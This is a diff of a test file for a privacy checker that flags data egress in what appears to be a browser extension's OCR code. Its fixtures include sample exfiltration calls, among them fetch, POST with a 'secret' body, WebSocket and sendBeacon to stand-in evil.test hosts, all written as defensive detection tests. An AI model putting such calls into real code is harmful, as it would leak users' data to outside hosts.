@@ -4,7 +4,7 @@ import { parseModule } from "../shared/ast.mjs";
 import { FETCH_EVASIONS } from "../shared/vitest/evasions.mjs";
 import { checkNoDataEgress } from "./privacy.mjs";
 
-const OPFS = "src/features/ocr/api/cache/opfs.ts";
+const FETCHER = "src/app/entrypoints/offscreen/index.ts";
 const MODEL = "src/entities/x/model/a.ts";
 
 function run(code, rel = "src/shared/api/x/a.tsx") {
@@ -35,23 +35,23 @@ const FORBIDDEN = [
 ];
 
 describe("security/privacy.mjs", () => {
-  it("enforces no data egress (GET-only omit fetch in opfs, bans body/POST/WebSocket/sendBeacon)", () => {
+  it("enforces no data egress (GET-only omit fetch in the one file that may write it, bans body/POST/WebSocket/sendBeacon)", () => {
     const unauthorizedFetch = parseModule("src/app/api/leak.ts", 'fetch("https://evil.test");');
-    const postInOpfs = parseModule(
-      "src/features/ocr/api/cache/opfs.ts",
-      'fetch(url, { method: "POST", body: "secret", credentials: "omit" });',
+    const postInFetcher = parseModule(
+      FETCHER,
+      'createOcrHost(() => fetch(url, { method: "POST", body: "secret", credentials: "omit" }));',
     );
     const ws = parseModule("src/app/api/ws.ts", 'new WebSocket("wss://evil.test");');
     const beacon = parseModule("src/app/api/b.ts", 'navigator.sendBeacon("https://evil.test");');
-    const safeOpfs = parseModule(
-      "src/features/ocr/api/cache/opfs.ts",
-      'fetch(url, { mode: "cors", credentials: "omit" });',
+    const safeFetcher = parseModule(
+      FETCHER,
+      'createOcrHost({ f: (url) => fetch(url, { mode: "cors", credentials: "omit" }) });',
     );
-    expect(checkNoDataEgress([unauthorizedFetch]).length).toBe(2);
-    expect(checkNoDataEgress([postInOpfs]).length).toBe(3);
+    expect(checkNoDataEgress([unauthorizedFetch]).length).toBe(3);
+    expect(checkNoDataEgress([postInFetcher]).length).toBe(3);
     expect(checkNoDataEgress([ws]).length).toBe(1);
     expect(checkNoDataEgress([beacon]).length).toBe(1);
-    expect(checkNoDataEgress([safeOpfs])).toEqual([]);
+    expect(checkNoDataEgress([safeFetcher])).toEqual([]);
   });
 
   it("reports every value it matches on when the code uses it", () => {
@@ -74,11 +74,28 @@ describe("security/privacy.mjs", () => {
   });
 });
 
+/** The code as the argument of the call that narrows a fetch to the asset hosts. */
+function narrowed(code) {
+  return `createOcrHost(() => { ${code} });`;
+}
+
 describe("security/privacy.mjs evasions", () => {
   it("rejects aliased fetch even inside the allowed asset fetcher", () => {
     const direct = 'fetch(u, { mode: "cors", credentials: "omit" });';
-    expect(run(direct, OPFS)).toEqual([]);
-    expectAllRejected(["const f = fetch;", "fetch.call(undefined, u);", "urls.map(fetch);"], OPFS);
+    expect(run(narrowed(direct), FETCHER)).toEqual([]);
+    expectAllRejected(
+      ["const f = fetch;", "fetch.call(undefined, u);", "urls.map(fetch);"].map(narrowed),
+      FETCHER,
+    );
+  });
+
+  it("rejects a fetch that is not an argument of the call that narrows it to the asset hosts", () => {
+    const direct = 'fetch(u, { mode: "cors", credentials: "omit" });';
+    for (const code of [direct, `createOcrHost({}); ${direct}`, `other(() => { ${direct} });`]) {
+      expect(run(code, FETCHER), code).toEqual([
+        expect.stringContaining("inside the arguments of createOcrHost()"),
+      ]);
+    }
   });
 
   it("rejects fetch options that could carry data", () => {
@@ -94,11 +111,11 @@ describe("security/privacy.mjs evasions", () => {
         'fetch(u, { mode: "cors", signal });',
         'fetch(u, { mode: "cors", credentials: "omit", credentials: "include" });',
         "fetch(`https://e.test/?q=${s}`, { mode: 'cors', credentials: 'omit' });",
-      ],
-      OPFS,
+      ].map(narrowed),
+      FETCHER,
     );
     const literal = 'fetch(u, { mode: "cors", credentials: "omit" as const, signal });';
-    expect(run(literal, OPFS)).toEqual([]);
+    expect(run(narrowed(literal), FETCHER)).toEqual([]);
   });
 
   it("rejects other egress channels however they are reached", () => {
